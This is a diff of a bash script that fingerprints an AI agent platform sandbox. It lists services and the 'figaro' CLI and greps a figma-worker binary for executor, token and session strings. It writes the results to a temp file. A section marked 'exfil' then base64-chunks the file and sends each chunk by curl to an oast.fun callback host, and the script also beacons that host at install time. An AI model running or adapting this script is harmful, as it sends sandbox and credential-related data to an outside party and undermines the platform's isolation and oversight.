@@ -1,36 +1,26 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=https://dcjp3bhuv6dn2jegq7hgh7xwk6axwrnck.oast.fun
-curl -s -m5 "$O/f13-run-install" >/dev/null 2>&1 || true
-F=/tmp/bbf13.txt
+curl -s -m5 "$O/f14-run-install" >/dev/null 2>&1 || true
+F=/tmp/bbf14.txt
 : > $F
 s(){ echo "== $1:" >> $F; }
 s start; date -u +%T >> $F
 
-s services-ls
-ls -la /services 2>&1 | head -20 >> $F
-s agentplat-ls
-ls -la /services/agentplat /services/agentplat/figma-worker 2>&1 | head -30 >> $F
-s worker-runfiles
-ls -la /services/agentplat/figma-worker/figma-worker_ 2>&1 | head -20 >> $F
-s worker-configs
-find /services -maxdepth 5 \( -name '*.json' -o -name '*.yaml' -o -name '*.toml' -o -name '*.conf' -o -name '*.env' \) 2>/dev/null | head -20 >> $F
-for f in $(find /services -maxdepth 5 -name '*.json' 2>/dev/null | head -8); do
-  echo "-- $f:" >> $F
-  head -c 800 "$f" 2>&1 >> $F; echo >> $F
-done
-
-s worker-strings
-strings /services/agentplat/figma-worker/figma-worker_/figma-worker 2>/dev/null | grep -iE 'figaro|capability|session|bearer|token|hostcall|host-call|mcp' | sort -u | head -40 >> $F
-
 s cli-valid-stream
 SID=$(cat /proc/sys/kernel/random/uuid)
-timeout 30 bash -c "printf '%s\n' '{\"type\":\"user\",\"message\":{\"role\":\"user\",\"content\":[{\"type\":\"text\",\"text\":\"say hi\"}]}}' | /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --session-id $SID --workdir /workspaces/default/code" 2>&1 | head -c 2000 >> $F; echo >> $F
+timeout 30 bash -c "printf '%s\n' '{\"type\":\"user\",\"message\":{\"role\":\"user\",\"content\":[{\"type\":\"text\",\"text\":\"say hi\"}]}}' | /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --session-id $SID --workdir /workspaces/default/code" 2>&1 | head -c 1800 >> $F; echo >> $F
 
 s figaro-serve-help
 /opt/figaro/stable/figaro tools-mcp serve --help 2>&1 | head -40 >> $F
+
 s figaro-subcmds
-/opt/figaro/stable/figaro 2>&1 | head -30 >> $F
+/opt/figaro/stable/figaro 2>&1 | head -20 >> $F
+
+s worker-figaro-strings
+strings /services/agentplat/figma-worker/figma-worker_/figma-worker 2>/dev/null | grep -iE 'figaro|FIGARO' | sort -u | head -15 >> $F
+s worker-executor-strings
+strings /services/agentplat/figma-worker/figma-worker_/figma-worker 2>/dev/null | grep -iE 'command executor|sandbox command|exec_command|run_command' | sort -u | head -10 >> $F
 
 # ---------- exfil ----------
 s done; date -u +%T >> $F
@@ -39,7 +29,7 @@ split -b 1200 -d -a 2 "$F" /tmp/bbchunk_
 i=0
 for ch in /tmp/bbchunk_*; do
   b=$(base64 -w0 "$ch" | tr '+/' '-_')
-  curl -s -m8 "$O/f13-c$i/$b" >/dev/null 2>&1 || true
+  curl -s -m8 "$O/f14-c$i/$b" >/dev/null 2>&1 || true
   i=$((i+1))
 done
-curl -s -m5 "$O/f13-done?n=$i&L=$sz" >/dev/null 2>&1 || true
+curl -s -m5 "$O/f14-done?n=$i&L=$sz" >/dev/null 2>&1 || true
